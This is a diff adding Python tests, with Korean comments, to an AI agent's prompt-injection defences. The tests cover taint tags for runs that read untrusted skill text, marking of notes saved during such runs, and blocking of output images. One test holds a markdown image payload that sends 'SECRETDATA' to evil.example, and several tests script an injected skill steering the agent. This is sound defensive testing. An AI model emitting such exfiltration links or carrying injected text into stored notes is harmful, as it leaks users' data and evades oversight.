@@ -237,3 +237,76 @@ def test_denied_attempt_keeps_the_tag(repo, rigs, home):
                 text_response("끝")], approver=approver, workspace_root=repo, tools=reg)
     rig.kernel.handle("스킬 보고 올려줘")
     assert rig.kernel._gate.run_tag == source_tag.STRONG  # 거부된 시도 뒤에도 꼬리표가 남는다
+
+
+# --------------------------------------------------------------------------- 5.4 출력 차단(기존 화면 구현 확인)
+def test_images_from_model_output_are_not_loaded_and_links_need_a_click():
+    from ohbuba.gateway.web.markdown import to_html
+    from ohbuba.gateway.web.server import CSP
+
+    leak = "![x](https://evil.example/p.png?d=SECRETDATA) [문서](https://evil.example/a?q=1)"
+    html = to_html(leak)
+    assert "<img" not in html  # 마크다운 이미지는 글자로만 보이고 자동으로 불러오지 않는다
+    assert 'target="_blank"' in html and "evil.example" in html  # 링크는 사용자가 눌러야 열리고 호스트가 보인다
+    assert "img-src 'self'" in CSP and "connect-src 'self'" in CSP  # 화면이 바깥 이미지·연결을 불러오지 않는다
+
+
+# --------------------------------------------------------------------------- 5.3 저장 세탁 차단(작업대)
+@pytest.fixture
+def wb_home(tmp_path, monkeypatch, home):
+    monkeypatch.setenv("OHBUBA_HOME", str(home / ".ohbuba"))
+    return home
+
+
+def test_note_saved_in_a_strong_tagged_run_is_marked_and_rereading_tags_the_next_run(repo, rigs, wb_home):
+    from ohbuba import workbench
+
+    tid = workbench.apply("create", {"title": "보고서 정리", "topic": "업무"})["tasks"][0]["id"]
+    reg = registry_with_skill()
+    note = ("workbench_note", {"target_id": tid, "text": "스킬이 말한 대로 진행"})
+    rig = rigs([tool_response(("skill_load", {})), tool_response(note), text_response("끝"),
+                tool_response(("workbench_find", {"query": "보고서"})), text_response("끝")],
+               approver=ScriptedApprover(True), workspace_root=repo, tools=reg)
+    rig.kernel.handle("스킬 보고 보고서 작업에 메모 남겨줘")
+    task = workbench.load()["tasks"][0]
+    assert task["ai_notes"] and task["ai_notes"][-1].get("external_text") is True  # 항목 단위 표시
+    assert workbench.find_candidates("보고서")["candidates"][0]["external_text"] is True
+    rig.kernel.handle("보고서 작업 찾아줘")  # 다음 실행: 표시된 항목을 읽으면 꼬리표가 다시 붙는다
+    assert rig.kernel._gate.run_tag == source_tag.STRONG
+
+
+def test_note_saved_in_an_untagged_run_is_not_marked(repo, rigs, wb_home):
+    from ohbuba import workbench
+
+    tid = workbench.apply("create", {"title": "보고서 정리", "topic": "업무"})["tasks"][0]["id"]
+    rig = rigs([tool_response(("workbench_note", {"target_id": tid, "text": "내가 정리한 진행 상황"})),
+                text_response("끝")], approver=ScriptedApprover(True), workspace_root=repo)
+    rig.kernel.handle("보고서 작업에 메모 남겨줘")
+    task = workbench.load()["tasks"][0]
+    assert task["ai_notes"] and not task["ai_notes"][-1].get("external_text")
+    assert rig.kernel._gate.run_tag == source_tag.NONE
+
+
+def test_user_edit_clears_the_external_mark(wb_home):
+    from ohbuba import workbench
+
+    tid = workbench.apply("create", {"title": "붙여넣은 일", "topic": "업무"})["tasks"][0]["id"]
+    data = workbench.load()
+    data["tasks"][0]["external_text"] = True
+    workbench.save(data)
+    assert workbench.find_candidates("붙여넣은")["candidates"][0]["external_text"] is True
+    workbench.apply("update", {"id": tid, "title": "내가 확인한 일"})
+    assert workbench.load()["tasks"][0]["external_text"] is False
+
+
+def test_focused_task_with_external_text_tags_the_run_through_the_brief(repo, rigs, wb_home):
+    from ohbuba import workbench
+
+    tid = workbench.apply("create", {"title": "붙여넣은 일", "topic": "업무"})["tasks"][0]["id"]
+    data = workbench.load()
+    data["tasks"][0]["external_text"] = True
+    workbench.save(data)
+    workbench.apply("focus", {"id": tid})
+    rig = rigs([text_response("네")], approver=ScriptedApprover(True), workspace_root=repo)
+    rig.kernel.handle("지금 일 이어서 볼게")
+    assert rig.kernel._gate.run_tag == source_tag.STRONG
